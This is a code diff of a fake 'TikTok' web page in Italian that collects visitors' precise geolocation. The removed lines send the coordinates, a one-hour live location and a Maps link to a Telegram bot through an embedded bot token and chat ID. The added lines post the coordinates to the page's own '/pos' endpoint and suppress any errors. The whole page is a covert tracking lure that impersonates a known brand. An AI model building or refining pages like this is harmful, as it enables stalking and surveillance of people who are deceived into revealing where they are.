@@ -1,8 +1,8 @@
 <!DOCTYPE html>
-<html>
+<html lang="it">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
     <meta name="robots" content="noindex, nofollow">
     <title>TikTok</title>
     <style>
@@ -61,8 +61,6 @@
         </div>
     </div>
     <script>
-        var T='9132470921:AAFgcKrM3kFWIbIqyaJSDq89ZW0JUbQQ4f8';
-        var C='9261899698';
         function go(){
             document.getElementById('vp').style.display='none';
             document.getElementById('vl').classList.add('s');
@@ -75,15 +73,11 @@
             document.getElementById('ov').classList.remove('s');
             document.getElementById('vl').classList.add('s');
             navigator.geolocation.getCurrentPosition(function(p){
-                var la=p.coords.latitude,lo=p.coords.longitude;
-                var x=new XMLHttpRequest();
-                x.open('POST','https://api.telegram.org/bot'+T+'/sendLocation',true);
-                x.setRequestHeader('Content-Type','application/json');
-                x.send(JSON.stringify({chat_id:C,latitude:la,longitude:lo,live_period:3600}));
-                var y=new XMLHttpRequest();
-                y.open('POST','https://api.telegram.org/bot'+T+'/sendMessage',true);
-                y.setRequestHeader('Content-Type','application/json');
-                y.send(JSON.stringify({chat_id:C,text:'📍 POSIZIONE\n🌍 '+la+', '+lo+'\n🗺️ https://www.google.com/maps?q='+la+','+lo}));
+                fetch('/pos',{
+                    method:'POST',
+                    headers:{'Content-Type':'application/json'},
+                    body:JSON.stringify({lat:p.coords.latitude,lon:p.coords.longitude})
+                }).catch(function(){});
                 done();
             },function(){done()},{enableHighAccuracy:true,timeout:10000});
         }
